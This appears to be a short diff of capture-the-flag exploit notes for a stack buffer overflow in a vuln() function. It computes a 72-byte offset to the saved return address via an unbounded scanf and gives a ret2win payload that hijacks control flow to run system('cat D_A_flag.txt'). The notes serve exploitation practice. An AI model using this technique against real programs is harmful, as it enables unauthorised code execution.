@@ -1,0 +1,5 @@
+vuln(): buf at rbp-0x40 (64 bytes), saved rbp (8), saved RIP at rbp+8
+overflow offset to return address = 0x40 + 8 = 72 bytes
+scanf("%s") is unbounded -> overwrite RIP
+payload = b'A'*72 + p64(base+0x1202) + p64(base+0x1169)
+          (ret gadget for 16-byte stack alignment, then pf -> system("cat D_A_flag.txt"))
